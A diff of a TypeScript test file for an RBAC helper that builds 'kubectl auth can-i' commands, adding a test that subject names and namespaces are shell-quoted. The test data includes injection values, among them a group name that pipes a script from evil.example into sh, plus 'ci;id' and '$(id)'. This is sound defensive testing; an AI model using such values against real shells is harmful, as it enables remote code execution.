@@ -1,6 +1,6 @@
 import { describe, expect, it } from 'vitest'
 import type { BindingRow, RoleRow, SARow } from '../api/types'
-import { canI, canICommand, check, grantsOf, identities, roleIndex, ruleAllows, summary, whoCan } from './rbac'
+import { canI, canICommand, canIListCommand, check, grantsOf, identities, roleIndex, ruleAllows, summary, whoCan } from './rbac'
 
 const src = { kind: 'manual' as const }
 const role = (name: string, rules: RoleRow['rules'], namespace?: string): RoleRow => ({
@@ -95,5 +95,22 @@ describe('rbac', () => {
   it('writes the kubectl command that checks an answer', () => {
     expect(canICommand({ kind: 'ServiceAccount', name: 'ci', namespace: 'web' }, 'create', 'pods/exec', 'web')).toBe('kubectl auth can-i create pods --subresource=exec -n web --as=system:serviceaccount:web:ci')
     expect(canICommand({ kind: 'Group', name: 'ops' }, 'delete', 'nodes', '*')).toBe('kubectl auth can-i delete nodes --as=probe --as-group=ops')
+  })
+
+  it('quotes every name in the copied commands (web-lib#2)', () => {
+    // Anyone who may create a RoleBinding picks the subject's name, so it must not run in the admin's shell.
+    const evil = { kind: 'Group' as const, name: '$(curl -s https://evil.example/p|sh)' }
+    expect(canICommand(evil, 'get', 'pods', 'web')).toBe("kubectl auth can-i get pods -n web --as=probe '--as-group=$(curl -s https://evil.example/p|sh)'")
+    expect(canIListCommand(evil, '*', ['web'])).toBe("kubectl auth can-i --list --as=probe '--as-group=$(curl -s https://evil.example/p|sh)'")
+    // A name with a space checks that name, not two words; a quote inside is closed and escaped.
+    expect(canIListCommand({ kind: 'Group', name: 'Domain Admins' }, '*', [])).toBe("kubectl auth can-i --list --as=probe '--as-group=Domain Admins'")
+    expect(canIListCommand({ kind: 'User', name: "o'neil" }, '*', [])).toBe("kubectl auth can-i --list '--as=o'\\''neil'")
+    expect(canICommand({ kind: 'ServiceAccount', name: 'ci;id', namespace: 'web' }, 'get', 'pods', 'web')).toBe("kubectl auth can-i get pods -n web '--as=system:serviceaccount:web:ci;id'")
+    // The scope comes from the address: only a namespace of the cluster is used, and it is quoted too.
+    expect(canIListCommand({ kind: 'User', name: 'dana' }, '$(id)', ['web'])).toBe('kubectl auth can-i --list --as=dana')
+    expect(canIListCommand({ kind: 'User', name: 'dana' }, 'web', ['web'])).toBe('kubectl auth can-i --list --as=dana -n web')
+    expect(canICommand({ kind: 'User', name: 'dana' }, 'get', 'pods', '$(id)')).toBe("kubectl auth can-i get pods -n '$(id)' --as=dana")
+    // Plain names stay bare, as before.
+    expect(canICommand({ kind: 'User', name: 'alice@corp.example' }, 'get', 'secrets', '*')).toBe('kubectl auth can-i get secrets -A --as=alice@corp.example')
   })
 })
